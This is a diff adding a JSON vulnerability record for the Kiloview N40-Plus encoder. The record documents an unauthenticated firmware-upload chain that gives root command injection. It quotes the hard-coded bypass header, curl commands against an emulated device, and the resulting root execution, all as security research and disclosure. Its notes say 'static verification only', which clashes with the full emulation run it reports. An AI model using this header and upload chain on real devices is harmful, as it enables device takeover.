@@ -1,0 +1,29 @@
+{
+  "id": "B06-12",
+  "vendor": "Kiloview",
+  "product": "N40-Plus",
+  "title": "Unauthenticated firmware upload via hard-coded API bypass leads to pre-verification root command injection in process-firmware",
+  "cwe": "CWE-306",
+  "cvss31": "9.8 CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+  "status": "confirmed",
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3.png",
+    "image/4.png",
+    "image/5.png"
+  ],
+  "emulation": {
+    "level": "full_system",
+    "status": "confirmed",
+    "arch": "armv7 (Xilinx Zynq-7000, Cortex-A9, 32-bit LE); vendor kernel Linux 5.4.0-xilinx-v2020.1; qemu-system-arm -M xilinx-zynq-a9",
+    "command": "qemu-system-arm -M xilinx-zynq-a9 -m 1024 -smp 1 -kernel zImage -initrd initramfs_emu.cpio.gz -dtb system.dtb -append 'console=ttyPS0,115200 earlyprintk uio_pdrv_genirq.of_id=generic-uio root=/dev/ram0 rw cma=400M rdinit=/emu-init' -drive file=disk.qcow2,if=sd,format=qcow2 -nic user,model=cadence_gem,hostfwd=tcp:127.0.0.1:38281-:80 -display none -serial null -serial file:console.log;  curl -X POST http://127.0.0.1:38281/api/v1/firmware/upgrade  (control, no header);  curl -X POST -H 'platform: this-is-made-by-kiloview-for-platform-login' http://127.0.0.1:38281/api/v1/firmware/upgrade;  curl -H 'platform: this-is-made-by-kiloview-for-platform-login' -F 'file=@B06-12-poc.bin' http://127.0.0.1:38281/api/v1/firmware/upgrade",
+    "observed": "Full chain reproduced on the vendor kernel + vendor initramfs + vendor rootfs. Control request without the header: {\"result\":\"error\",\"msg\":\"Invalid token\"}; with the hard-coded platform header the same request reaches the upgrade handler (\"reason\":\"api:execute\",\"module\":\"firmware\",\"method\":\"upgrade\") and the upload of the crafted file (5184 bytes, md5 f27e5da7a20dcd1367de08232e123c4f, all-zero SIGN) is answered {\"result\":\"ok\"}. The device reboots by itself (runlevel 6); on the next boot the vendor initramfs logs 'Found 1 regular file(s) to process in /media/sd-mmcblk0p4' / '[1/1] Processing: B06-12-poc.bin', then the serial console shows the injected header lines '[B06-12-PoC] injected header code is running inside: /usr/bin/process-firmware' and 'pid=386 uid=0 parent=init pid1=init' between 'starting process-firmware ...' (08:00:38) and \"WARN: process-firmware 'B06-12-poc.bin' failed with exit code 1\" (08:00:42). The vendor log read back from the data partition records \"sign check: expect '00000000000000000000000000000000', got 'a0f5514ed05a2d5261388c493681cd79'\" and 'sign check FAILED'; the file is deleted from p4, but /INJECTED_MARKER.txt (0644 root:root) persisted on the root filesystem and the device boots normally (GET / -> 200 OK).",
+    "screenshots": [
+      "image/6_emulation.png",
+      "image/7_emulation.png"
+    ],
+    "reason": "Level 1 full-system QEMU (vendor kernel, initramfs kept byte-identical with one appended GPIO shim /emu-init, vendor rootfs in the vendor partition layout). All three mechanisms of the report were confirmed dynamically. Refined by the run: a request without any token is aborted in the access phase ('Invalid token'), so the hard-coded header is required (static observation (ii) not confirmed for this case); nginx also listens on 443 in the same server block. Limitations: a VM booted from the freshly built factory-state image did not open TCP/80 within 11 minutes (cause not investigated), so the evidence run starts from the disk after that first boot completed; the ten web/update files involved were read back and are md5-identical to rootfs.tar.gz."
+  },
+  "notes": "Static verification only (no firmware/device execution). Chain: hard-coded 'platform: this-is-made-by-kiloview-for-platform-login' header bypass in access.lua:14-17 -> unauthenticated POST /api/v1/firmware/upgrade -> upgradeProc.lua:25 copies file to /media/sd-mmcblk0p4 -> Reboot(2) -> init:121 runs process-firmware -> process-firmware:91 sources attacker-controlled header as root before the kilofirm --sign check (:112/:175). Secondary: kilofirm 'signature' is a keyless MD5-variant 32-hex digest (MD5 IV built at 0x8d6-0x8fa, shift table .data 0x12158, 256-byte table pointer .data 0x12054, libc-only imports), CHA stored in the plaintext header, payload = 256-byte periodic XOR, update.sh:273-317 fail-open on missing .checksum, no anti-rollback (update.sh:867-870). Corrections vs earlier internal analysis: access.lua bypass is at lines 14-17 (not 12-14); initramfs has 1304 cpio members (not 766); do_update=init:81-146, do_web_update=init:306-374; kilofirm key-table pointer is .data 0x12054. Limitation: exact --sign transformation not reproduced offline (no disassembler on host); all other line references confirmed. poc/build_header.py builds the crafted file (harmless marker command)."
+}
